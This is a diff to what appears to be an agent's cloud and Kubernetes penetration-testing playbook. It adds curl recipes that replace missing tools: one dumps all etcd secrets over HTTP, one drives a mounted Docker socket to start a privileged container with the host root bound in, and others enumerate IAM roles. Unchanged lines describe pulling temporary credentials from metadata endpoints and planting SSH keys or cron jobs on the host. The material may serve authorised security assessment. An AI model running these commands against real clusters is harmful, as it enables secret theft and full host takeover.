@@ -25,7 +25,7 @@ curl -sk https://TARGET:6443/api/v1/pods
 - Anonymous `system:anonymous` access to `/api` or `/apis` is a finding. Enumerate what it can read.
 - `/api/v1/secrets` readable anonymously is critical.
 - Kubelet: `curl -sk https://TARGET:10250/pods`, `/metrics`, `/healthz`. `10255` is the old read-only port.
-- etcd: `2379`/`2380`. `etcdctl --endpoints=... get / --prefix --keys-only` with no auth dumps every secret.
+- etcd: `2379`/`2380`. `etcdctl --endpoints=... get / --prefix --keys-only` with no auth dumps every secret. **etcdctl is not in the image** — the same dump over HTTP: `curl -s "http://TARGET:2379/v3/kv/range" -X POST -d '{"key":"Lw==","range_end":"AA==","keys_only":true}'` (base64 `/` and `\0`), then `v3/kv/range` per key.
 - Dashboard: `8443`/`30000+`. Check for skip-login and default tokens.
 
 ## Phase 2: RBAC and service accounts
@@ -43,7 +43,7 @@ curl -sk https://TARGET:6443/api/v1/pods
 - `hostPath: /` → read the host filesystem, drop a key in `/root/.ssh`, or write a cron.
 - `hostPID`/`hostNetwork` → `nsenter` into PID 1, or sniff host traffic.
 - `CAP_SYS_ADMIN` → `mount` the host device.
-- Docker socket mounted (`/var/run/docker.sock`) → `docker run -v /:/host --privileged` and read everything.
+- Docker socket mounted (`/var/run/docker.sock`) → `docker run -v /:/host --privileged` and read everything. **docker CLI is not in the image** — drive the socket with `curl --unix-socket /var/run/docker.sock`: `POST /v1.41/containers/create` with the bind+privileged HostConfig, then `POST /containers/ID/start` and `POST /containers/ID/exec`.
 - Check `/proc/1/cgroup` and `/.dockerenv` to confirm you are in a container before claiming escape.
 
 ## Phase 4: cloud storage and IAM
@@ -51,13 +51,13 @@ curl -sk https://TARGET:6443/api/v1/pods
 - Buckets: `https://BUCKET.s3.amazonaws.com/`, `https://storage.googleapis.com/BUCKET`, `https://BUCKET.blob.core.windows.net/`. Try `?list-type=2` for listing.
 - Name patterns: `target`, `target-backup`, `target-dev`, `target-prod`, `target-assets`, `target-logs`.
 - Public write is a separate, higher finding than public read — test with a small object.
-- IAM: from a metadata credential, `aws sts get-caller-identity`, then `aws iam list-attached-role-policies` and `list-role-policies`. Over-permission (`*:*`) is the finding.
+- IAM: from a metadata credential, `aws sts get-caller-identity`, then `aws iam list-attached-role-policies` and `list-role-policies`. Over-permission (`*:*`) is the finding. The `aws` CLI is not in the image — `pip3 install --break-system-packages awscli`, or hit the same APIs with a SigV4 `curl`.
 - Check for long-lived keys in bucket objects, CI configs, and `.env` files.
 
 ## Phase 5: metadata credential chain
 
 - From SSRF or a pod: `http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE` returns temporary keys.
-- Export them and run `aws sts get-caller-identity` to confirm, then enumerate.
+- Export them and run `aws sts get-caller-identity` to confirm, then enumerate (same CLI caveat as above).
 - GCP: `metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token` with `Metadata-Flavor: Google`.
 - Azure: managed identity endpoint `169.254.169.254/metadata/identity/oauth2/token?resource=...` with `Metadata: true`.
 
@@ -65,11 +65,11 @@ curl -sk https://TARGET:6443/api/v1/pods
 
 | Tool | Use | Notes |
 |---|---|---|
-| kubectl | all cluster work | needs a token or kubeconfig |
-| curl | API, kubelet, metadata, buckets | always available |
-| etcdctl | etcd dump | needs the binary |
-| aws / gcloud / az CLI | IAM enumeration | needs the credential |
-| kube-hunter | automated cluster sweep | python; verify before use |
+| kubectl | all cluster work | in image; needs a token or kubeconfig |
+| curl | API, kubelet, metadata, buckets, etcd, docker socket | always available |
+| etcdctl | etcd dump | **not in image**; curl recipe above |
+| aws / gcloud / az CLI | IAM enumeration | **not in image**; `pip3 install --break-system-packages awscli` or use the raw signed HTTP call |
+| kube-hunter | automated cluster sweep | **not in image**: `pip3 install --break-system-packages kube-hunter` |
 
 ## Completion self-check
 
